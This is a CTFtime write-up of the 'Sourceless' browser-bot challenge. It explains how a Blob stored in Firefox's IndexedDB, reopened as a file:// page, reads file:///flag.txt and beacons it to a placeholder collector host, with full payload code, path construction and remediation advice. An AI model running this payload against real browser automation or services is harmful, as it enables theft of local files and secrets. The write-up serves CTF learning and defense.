@@ -1,0 +1,165 @@
+CTFtime.org / Human vs Machine 01 / Sourceless / Writeup
+CTFs
+Upcoming
+Archive
+Past events
+Tasks
+Writeups
+Calendar
+Teams
+Rating
+Compare
+Create new team
+Get team members
+FAQ
+Contact us
+For organizers
+Feedback
+About
+Sign in
+Home
+/
+CTF events
+/
+Human vs Machine 01
+/
+Tasks
+/
+Sourceless
+/
+Writeup
+Sourceless
+by
+PSYCH
+/
+PS7CH
+Rating:
+4.0
+SOURCELESS
+PS7CH · Cyborg · 12/7/2026, 11:36:40 AM
+SOURCELESS
+HVM CTF Write-up
+Author: PS7CH
+Category: Web / Browser Security
+Difficulty: Ahhhhhhh Still Hurts
+Flag: HVM{w5_sourceless_0532a1564873}`
+## Executive summary
+SOURCELESS is a browser-bot challenge in which the submitted URL is visited by a privileged Firefox instance. The flag is not exposed by the web application itself; it is stored as a local file at `file:///flag.txt` inside the bot’s container. The solve uses two visits and a persistent browser-profile artifact:
+1. Serve an HTML page from a controlled HTTPS origin. When the bot visits it, JavaScript writes a crafted HTML `Blob` into IndexedDB.
+2. Firefox persists the blob’s bytes on disk. Submit the corresponding `file://` path so the bot opens the stored HTML as a local-file document.
+3. In the challenge’s Puppeteer/Firefox configuration, local files are treated as same-origin because `security.fileuri.strict_origin_policy` is disabled. The blob page can therefore fetch `file:///flag.txt` and send the response to a callback endpoint.
+The main operational challenge is identifying the correct Firefox `userContextId` in the persisted-storage path. The successful context was `7413`.
+## Challenge behavior
+The challenge page is a minimal URL-submission form. Submitting a URL places it in a queue for an administrator-controlled browser. The page does not return the visited page’s contents, DOM, or screenshot, so the interaction is effectively blind: any useful data must be sent out by the page being visited.
+The bot’s browser has filesystem access to the challenge container. The flag is available at:
+```text
+file:///flag.txt
+```
+A normal HTTPS page cannot read that file. The key is to get HTML executed under a `file://` origin without needing an ordinary file download.
+## Vulnerability chain
+### 1. Firefox’s relaxed local-file origin policy
+The bot runs Firefox under Puppeteer with `security.fileuri.strict_origin_policy` disabled. Under this configuration, local documents are treated as same-origin with other local documents. That makes a page opened from the `file://` scheme capable of reading another local file, including `/flag.txt`.
+This is a browser-automation configuration weakness rather than a defect in the challenge’s URL form. Firefox’s normal protections should prevent one local file from freely reading another; the automation preference weakens that isolation. A related discussion of the behavior is documented in the browser-security reference and the original Sourceless write-up.[1][2]
+### 2. Writing HTML to the browser profile with IndexedDB
+Automatic downloads were not required. A page on a controlled origin can store a `Blob` in IndexedDB. Firefox persists large blob data in its profile directory, where the blob content appears as a file. The database metadata and blob file are scoped to the origin and Firefox container (`userContextId`).
+The save page must be served from the same hostname used in the later storage-path URL. If the page is saved under one host but the submitted `file://` path names a different origin directory, the expected blob will not be present there.
+A simplified saver page is:
+```html
+<meta charset="utf-8">
+<title>Preparing local-file payload</title>
+<script>
+const callback = "https://YOUR-COLLECTOR.example/leak";
+const payload = `
+<html><body>
+<script>
+(async () => {
+try {
+const response = await fetch("file:///flag.txt");
+const flag = await response.text();
+navigator.sendBeacon(${JSON.stringify(callback)}, flag);
+} catch (e) {
+navigator.sendBeacon(${JSON.stringify(callback)}, "read failed: " + e);
+}
+})();
+<\/script>
+</body></html>`;
+const blob = new Blob([payload], { type: "text/html" });
+const request = indexedDB.open("myDB", 1);
+request.onupgradeneeded = () => request.result.createObjectStore("files");
+request.onsuccess = () => {
+const db = request.result;
+const tx = db.transaction("files", "readwrite");
+tx.objectStore("files").put(blob, "file1");
+tx.oncomplete = () => document.body.textContent = "saved";
+tx.onerror = () => document.body.textContent = "save failed";
+};
+request.onerror = () => document.body.textContent = "database open failed";
+</script>
+```
+The example escapes the closing script tag inside the JavaScript template literal. Without that escaping, the HTML parser may end the outer saver script early and prevent the IndexedDB write. A production payload should be checked in a local browser before being queued.
+### 3. Opening the persisted blob as a local HTML document
+The Firefox profile stores origin data below a path shaped like:
+```text
+/tmp/firefox-userdata/storage/default/https+++<tunnel-host>^userContextId=<N>/idb/<database-id>.files/1
+```
+For this solve, the storage entry used was:
+```text
+idb/2774579512mByD.files/1
+```
+and the successful `userContextId` was `7413`. The resulting reader URL therefore had this form:
+```text
+file:///tmp/firefox-userdata/storage/default/https+++<tunnel-host>^userContextId=7413/idb/2774579512mByD.files/1
+```
+Replace `<tunnel-host>` with the exact hostname that served the saver page. URL-encode the submitted value as needed so the `+` characters, caret, and nested URL survive the challenge form’s query-string parsing. In particular, do not accidentally substitute a different forwarding hostname between the save and read visits.
+Once Firefox opens the blob file as HTML under `file://`, its script fetches `file:///flag.txt` and sends the flag to the callback. The callback should accept POST requests because `navigator.sendBeacon` normally sends a POST body.
+## Identifying the correct storage context
+The database filename and `userContextId` are part of the storage path, so the reader URL must match the browser profile’s actual layout. The successful procedure was:
+1. Start a callback endpoint and a saver page under one stable HTTPS tunnel hostname.
+2. Queue the saver visit and wait for evidence that it completed. A callback from the saver can confirm the page loaded; an explicit save-complete beacon is more useful because it confirms the IndexedDB transaction finished.
+3. Construct a reader URL using the blob-file path and the same origin hostname.
+4. Determine the relevant `userContextId`. In this instance, the counter was estimated from the organizer’s progress information and the timing of earlier visits. A narrow sweep around that estimate found `7413`.
+5. Submit candidate reader URLs and watch the callback endpoint for a flag-shaped response.
+This is a stateful, timing-sensitive step. A high or inaccurate context estimate can waste visits. The save page and reader must also target the same bot profile and same origin. A missing callback alone is ambiguous: the cause may be an incorrect context, a mismatched hostname, a bad database-file path, a failed save, a malformed embedded script, or a blocked callback.
+## Result
+The blob page successfully read the local flag and beaconed it to the collector:
+```text
+HVM{w5_sourceless_0532a1564873}
+```
+## Common failure modes
+- **Origin mismatch:** The blob is stored under the origin of the saver page. A reader URL containing another host’s storage directory will not reach it.
+- **Incorrect `userContextId`:** Firefox stores origin data in a container-specific directory. A correct blob filename under the wrong context still yields no payload.
+- **Wrong IndexedDB path:** The blob is stored under the database’s generated directory, with the persisted content at the `.files/1` entry. Reversing these path components or guessing a different database ID results in a failed read.
+- **Malformed nested HTML:** A literal `</script>` in the saver’s outer script can terminate that script even when it appears inside a string. Escape the closing sequence in the outer HTML source, then confirm the stored blob contains valid HTML.
+- **No confirmation of persistence:** A page-load callback only proves navigation. Add a separate callback after the IndexedDB transaction’s `complete` event to prove the blob write finished.
+- **Callback mismatch:** Verify the endpoint accepts POST bodies and keep its hostname reachable for both the saver and the local-file payload.
+- **Unbounded queueing:** Admin visits are rate-limited and may be delayed. Confirm each stage before submitting many candidate paths.
+## Impact and remediation
+This attack turns a URL-visit bot into a local-file disclosure primitive. The root cause is giving untrusted submitted content access to a browser profile with local-file origin checks relaxed and sensitive files readable by the browser process.
+Recommended mitigations:
+- Run the bot in a disposable, unprivileged container with no sensitive files available to the browser user.
+- Keep Firefox’s `security.fileuri.strict_origin_policy` enabled. Do not weaken browser origin isolation for convenience.
+- Reject non-HTTP(S) navigation targets and apply an explicit URL allowlist where feasible. This is defense in depth; it does not replace filesystem isolation.
+- Use a fresh browser profile for every visit, and clear profile storage between jobs. Avoid sharing state across untrusted submissions.
+- Block local-file navigation and restrict network egress from the browser container.
+- Treat browser automation as executing attacker-controlled code. Apply process, filesystem, and network sandboxing accordingly.
+## References
+[1]:
+https://book.jorianwoltjer.com/web/client-side/headless-browsers
+"Headless browser security notes"
+[2]:
+https://gist.github.com/terjanq/4cb40653760c1ba8c33ee06be098d508
+"Sourceless write-up by terjanq"
+Original writeup
+(https://tools.openpandora.tech/writeups).
+Comments
+x
+Sign in with
+I don't remember
+Follow @CTFtime
+© 2012 — 2026 CTFtime team.
+All tasks and writeups are copyrighted by their respective authors.
+Privacy Policy
+.
+Hosting provided by
+Transdata
+.
